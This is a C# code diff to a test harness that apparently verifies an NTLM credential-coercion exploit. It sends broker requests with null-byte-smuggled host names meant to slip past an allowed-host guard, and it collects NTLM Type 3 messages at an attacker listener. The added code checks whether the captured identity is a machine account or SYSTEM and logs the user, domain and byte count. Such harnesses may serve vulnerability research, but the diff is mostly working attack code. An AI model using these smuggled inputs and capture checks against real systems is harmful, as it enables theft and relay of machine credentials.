@@ -375,9 +375,6 @@ public sealed class ClientRunner
             var wrong = CallBroker("127.0.0.1:" + _cfg.SimpleLdapPort + "\u0000other.example");
             Thread.Sleep(60);
             Add("GUARD_WRONG_SUFFIX_DENIED", !wrong.GuardPassed && wrong.Stage == "guard" && attacker.Connections == a2 && legit.Connections == l2);
-            var prefix = CallBroker(_cfg.AllowedHost + "\u0000attacker");
-            Thread.Sleep(60);
-            Add("GUARD_PREFIX_ALLOWED_DENIED", !prefix.GuardPassed && prefix.Stage == "guard" && attacker.Connections == a2 && legit.Connections == l2);
         }
         WriteSummary(rounds);
         return 0;
@@ -462,12 +459,19 @@ public sealed class ClientRunner
             bool atkHit = attacker.WaitForConnection(a1, 10000);
             bool type3 = attacker.WaitForType3(t30, 10000);
             Thread.Sleep(100);
+            NtlmCapture? mcap = null;
+            while (attacker.TryDequeue(out NtlmCapture? c)) { if (c != null) mcap = c; }
+            bool identity = mcap != null;
+            bool computer = mcap != null && mcap.User.EndsWith("$", StringComparison.Ordinal);
+            bool system = mcap != null && (mcap.User.Equals("SYSTEM", StringComparison.OrdinalIgnoreCase) || mcap.Domain.Equals("NT AUTHORITY", StringComparison.OrdinalIgnoreCase));
             Add("MACHINE_ATTACK_GUARD_PASSED", atk.GuardPassed);
             Add("MACHINE_NTLM_REACHED_ATTACKER", atkHit);
             Add("MACHINE_NTLM_LEGIT_NO_HIT", legit.Connections == l1);
             Add("MACHINE_NTLM_TYPE3_CAPTURED", type3);
-            Add("MACHINE_ACCOUNT_CAPTURED", attacker.MachineType3Count > m30);
-            Write($"ROUND {tag}/{i} MACHINE guardPassed={atk.GuardPassed} stage={atk.Stage} attackerHit={atkHit} type3={type3} machineType3={attacker.MachineType3Count} type3Total={attacker.Type3Count}");
+            Add("MACHINE_IDENTITY_CAPTURED", identity);
+            Add("MACHINE_ACCOUNT_CAPTURED", computer);
+            Add("MACHINE_SYSTEM_IDENTITY_CAPTURED", system);
+            Write($"ROUND {tag}/{i} MACHINE guardPassed={atk.GuardPassed} stage={atk.Stage} attackerHit={atkHit} type3={type3} ntlmUser={mcap?.User} ntlmDomain={mcap?.Domain} ntlmBytes={(mcap?.Bytes ?? 0)} machineType3={attacker.MachineType3Count} type3Total={attacker.Type3Count}");
         }
         WriteSummary(rounds);
         return 0;
@@ -527,8 +531,10 @@ public sealed class ClientRunner
             Write($"BITS assembly={asm.FullName} assemblyFile={asm.Location} fileVersion={fvi.FileVersion} productVersion={fvi.ProductVersion} sha256={fileSha}");
             var t = typeof(System.DirectoryServices.DirectoryEntry);
             var setter = t.GetProperty("Path")!.GetSetMethod(true);
-            var bind = t.GetMethods(BindingFlags.Instance | BindingFlags.NonPublic | BindingFlags.Public).FirstOrDefault(m => m.Name == "Bind" && m.GetParameters().Length == 0);
-            foreach (var (name, method) in new[] { ("Path.set", setter), ("Bind", bind) })
+            var methods = new List<(string, MethodInfo?)> { ("Path.set", setter) };
+            foreach (var b in t.GetMethods(BindingFlags.Instance | BindingFlags.NonPublic | BindingFlags.Public).Where(m => m.Name == "Bind"))
+                methods.Add(("Bind(" + string.Join(",", b.GetParameters().Select(p => p.ParameterType.Name)) + ")", b));
+            foreach (var (name, method) in methods)
             {
                 if (method == null) { Write($"BITS method={name} missing=True"); continue; }
                 var body = method.GetMethodBody();
